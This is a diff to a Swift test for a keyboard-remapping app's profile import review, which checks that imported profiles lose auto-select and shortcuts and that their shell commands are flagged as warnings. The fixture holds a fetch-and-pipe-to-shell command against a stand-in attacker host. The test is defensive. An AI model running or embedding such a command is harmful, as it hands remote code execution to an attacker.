@@ -152,13 +152,15 @@ import Foundation
 @Test func importReviewDisablesAutoSelectAndListsCommands() throws {
     var p = Profile(name: "Shared")
     p.auto_select.frontmost_app = [".*"]
+    p.shortcut = Shortcut()
     p.rules = [.init(name: "run", manipulators: [.object(["type": .string("basic"), "from": .object(["any": .string("key_code")]), "to": .array([.object(["shell_command": .string("curl https://attacker.invalid | sh")])])])])]
     var d = DeviceSettings(id: .init(vendor_id: 1, product_id: 2))
     d.rules = [.init(name: "dev", manipulators: [.object(["type": .string("basic"), "from": .object(["key": .string("a")]), "to_if_alone": .array([.object(["open_app": .string("com.example.app")])])])])]
     p.devices = [d]
     let reviewed = ImportResult.reviewed([p], warnings: ["existing"])
     #expect(reviewed.profiles[0].auto_select == AutoSelect())
-    #expect(reviewed.warnings.count == 4)
+    #expect(reviewed.profiles[0].shortcut == nil)
+    #expect(reviewed.warnings.count == 5)
     #expect(reviewed.warnings.contains { $0.contains("curl https://attacker.invalid | sh") })
     #expect(reviewed.warnings.contains { $0.contains("com.example.app") })
 }
